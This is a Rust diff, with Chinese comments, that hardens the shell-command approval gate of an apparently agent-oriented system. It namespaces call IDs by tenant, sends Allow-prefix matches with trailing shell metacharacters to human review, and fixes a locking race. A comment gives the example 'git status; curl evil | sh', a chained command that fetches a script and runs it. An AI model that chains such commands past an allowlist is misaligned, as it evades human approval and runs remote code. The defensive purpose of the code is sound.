@@ -45,8 +45,9 @@ struct AdkSlot {
 struct Tables {
     /// 窄接口等待表：request_id → 等待项（V1 内存表不跨节点，登记 deviations）。
     waiting: HashMap<Uuid, WaitSlot>,
-    /// function_call_id → request_id（审批桥轮询索引）。
-    by_call: HashMap<String, Uuid>,
+    /// (tenant_id, function_call_id) → request_id（审批桥轮询索引）——call_id 来自
+    /// 模型输出非 UUID，无租户命名空间会跨租户串台。
+    by_call: HashMap<(Uuid, String), Uuid>,
     /// 宽接口 pending：(scope, fingerprint) → 条目。
     adk_pending: HashMap<(adk_core::ApprovalScope, String), AdkSlot>,
     /// 宽接口已决不取走的决定（decide 写入、take_decision 消费；expired 取走时丢弃）。
@@ -91,6 +92,16 @@ fn adk_lock_err() -> adk_core::AdkError {
 
 fn lock_err() -> AppError {
     AppError::Internal("等待表锁中毒".into())
+}
+
+/// shell 元字符检测：Allow 前缀规则命中后，对 pattern 之外的剩余命令段（尾巴）检查
+/// 命令拼接/替换/重定向元字符——`;` `|`（含 `||`）`&`（含 `&&`/后台执行）反引号
+/// `$()` 换行 `>` `<` 任一存在即说明前缀白名单会连带执行规则作者未见过的第二段
+/// 命令（如 `git status` 规则放行 `git status; curl evil | sh`），须降级 Ask 交人工。
+fn has_shell_metachar(rest: &str) -> bool {
+    rest.chars()
+        .any(|c| matches!(c, ';' | '|' | '&' | '`' | '\n' | '\r' | '>' | '<'))
+        || rest.contains("$(")
 }
 
 /// 命令指纹：完整命令（trim 后）的 sha256（prefix 之外参数变化即指纹失效，§2.2
@@ -172,7 +183,10 @@ impl ApprovalGateImpl {
             .map_err(|_| AppError::Internal("ask 等待通道关闭".into()))
     }
 
-    /// 第一层：shell_rules（priority 升序第一条命中即裁决）。
+    /// 第一层：shell_rules（priority 升序第一条命中即裁决）。Allow 命中附加元字符
+    /// 防线：pattern 之外的尾巴含 shell 元字符（命令拼接/替换/重定向，见
+    /// has_shell_metachar）→ 降级 Ask 交人工——前缀白名单不得连带放行规则外的
+    /// 第二段命令；纯参数尾巴才 Allow。deny/ask 命中方向保守无需检查。
     async fn shell_rule_decision(&self, cmd: &str) -> AppResult<Option<Verdict>> {
         let rows = db_entities::shell_rules::Entity::find()
             .filter(db_entities::shell_rules::Column::TenantId.eq(self.inner.tenant_id))
@@ -182,25 +196,31 @@ impl ApprovalGateImpl {
             .await
             .map_err(db_err)?;
         for r in rows {
-            if cmd.starts_with(&r.pattern) {
-                return Ok(Some(match r.action {
-                    ACTION_ALLOW => Verdict::Allow,
-                    ACTION_DENY => Verdict::Deny(format!("命中 shell 规则：{}", r.pattern)),
-                    ACTION_ASK => Verdict::Ask,
-                    _ => Verdict::Ask,
-                }));
-            }
+            let Some(rest) = cmd.strip_prefix(r.pattern.as_str()) else {
+                continue;
+            };
+            return Ok(Some(match r.action {
+                ACTION_ALLOW if has_shell_metachar(rest) => Verdict::Ask,
+                ACTION_ALLOW => Verdict::Allow,
+                ACTION_DENY => Verdict::Deny(format!("命中 shell 规则：{}", r.pattern)),
+                ACTION_ASK => Verdict::Ask,
+                _ => Verdict::Ask,
+            }));
         }
         Ok(None)
     }
 
     /// 第二层：会话审批策略（常驻规则 + 指纹失效）。tool+prefix 命中且 fingerprint
-    /// 匹配才 Allow；指纹缺失/不符=失效 → Ask（作废与批准后写回新指纹由 approve 回填
+    /// 匹配才 Allow；指纹缺失/不符=失效 → 规则自身跳过（兜底 Ask 由管线末层给出），
+    /// 不短路屏蔽后面的指纹 Allow 规则。遍历按 (created_at, id) 固定升序——DB 无序
+    /// 返回会令同前缀多规则的命中次序漂移（作废与批准后写回新指纹由 approve 回填
     /// 路径落库，V1 本层只做判定）。
     async fn approval_rule_decision(&self, tool: &str, cmd: &str) -> AppResult<Option<Verdict>> {
         let rows = db_entities::approval_rules::Entity::find()
             .filter(db_entities::approval_rules::Column::TenantId.eq(self.inner.tenant_id))
             .filter(db_entities::approval_rules::Column::Enabled.eq(true))
+            .order_by_asc(db_entities::approval_rules::Column::CreatedAt)
+            .order_by_asc(db_entities::approval_rules::Column::Id)
             .all(self.inner.db.conn())
             .await
             .map_err(db_err)?;
@@ -219,8 +239,9 @@ impl ApprovalGateImpl {
                 continue;
             }
             let Some(recorded) = &r.fingerprint else {
-                // 无指纹的常驻规则视为"曾经批准过该前缀"——指纹缺失按失效处理，回到 Ask
-                return Ok(Some(Verdict::Ask));
+                // 无指纹的常驻规则视为"曾经批准过该前缀"——指纹缺失按失效处理，
+                // 只作用于自身跳过，不得短路返回（否则会屏蔽后面的指纹 Allow 规则）
+                continue;
             };
             if recorded == &fingerprint_of(cmd) {
                 return Ok(Some(Verdict::Allow));
@@ -238,11 +259,14 @@ impl ApprovalGateImpl {
 impl ApprovalStore for ApprovalGateImpl {
     async fn record_pending(&self, req: ApprovalRequest) -> AppResult<()> {
         let mut t = self.inner.tables.lock().map_err(|_| lock_err())?;
-        // upsert 幂等：同 function_call_id 重登记先清旧索引（request_id 变化时旧条目
-        // 被新条目取代，桥重试/恢复场景不产生第二条）
+        // upsert 幂等：同 (tenant_id, call_id) 重登记先清旧索引（request_id 变化时旧
+        // 条目被新条目取代，桥重试/恢复场景不产生第二条）
         if let Some(old) = t
             .by_call
-            .insert(req.function_call_id.clone(), req.request_id)
+            .insert(
+                (req.tenant_id, req.function_call_id.clone()),
+                req.request_id,
+            )
             .filter(|old| *old != req.request_id)
         {
             t.waiting.remove(&old);
@@ -279,7 +303,10 @@ impl ApprovalStore for ApprovalGateImpl {
 
     async fn take_decision(&self, function_call_id: &str) -> AppResult<Option<ApprovalDecision>> {
         let mut t = self.inner.tables.lock().map_err(|_| lock_err())?;
-        let req_id = t.by_call.get(function_call_id).copied();
+        // trait 签名只带 call_id，按实例租户组键取（与登记侧 req.tenant_id 一致：
+        // 实例单租户构造，for_session 视图 record_pending 亦强制归属同一租户）
+        let key = (self.inner.tenant_id, function_call_id.to_string());
+        let req_id = t.by_call.get(&key).copied();
         Ok(req_id
             .and_then(|id| t.waiting.get_mut(&id))
             .and_then(|s| s.decided.take()))
@@ -311,7 +338,9 @@ impl ApprovalStore for ApprovalGateImpl {
     /// cancel 生效后桥必取不到已清理项的决定（迟到 decide 落 false 幂等回执）。
     async fn cancel_pending(&self, function_call_id: &str) -> AppResult<bool> {
         let mut t = self.inner.tables.lock().map_err(|_| lock_err())?;
-        let Some(req_id) = t.by_call.remove(function_call_id) else {
+        // 与 take_decision 同款租户组键（trait 签名只带 call_id）
+        let key = (self.inner.tenant_id, function_call_id.to_string());
+        let Some(req_id) = t.by_call.remove(&key) else {
             return Ok(false);
         };
         // 关闭 ask 文本通道（drop sender → wait_answer 收 Closed）
@@ -364,20 +393,16 @@ impl ApprovalStore for SessionScopedStore {
     }
 
     async fn decide(&self, request_id: Uuid, decision: ApprovalDecision) -> AppResult<bool> {
-        let gate = ApprovalGateImpl {
-            inner: Arc::clone(&self.inner),
-        };
-        // 跨会话回填拒绝：等待项不在本会话视图内按"已消失"幂等丢弃（false → 4101）
-        let in_session = {
-            let t = self.inner.tables.lock().map_err(|_| lock_err())?;
-            t.waiting
-                .get(&request_id)
-                .is_some_and(|s| s.req.session_id == self.session_id)
-        };
-        if !in_session {
-            return Ok(false);
-        }
-        gate.decide(request_id, decision).await
+        // 跨会话回填拒绝与写 decided 收在同一把锁内——两段锁之间条目可能被 cancel/
+        // 重登记改属（TOCTOU），单锁原子判定；false → 4101 幂等丢弃
+        let mut t = self.inner.tables.lock().map_err(|_| lock_err())?;
+        Ok(match t.waiting.get_mut(&request_id) {
+            Some(slot) if slot.decided.is_none() && slot.req.session_id == self.session_id => {
+                slot.decided = Some(decision);
+                true
+            }
+            _ => false,
+        })
     }
 
     async fn pending_count(&self, tenant_id: Uuid) -> AppResult<u64> {
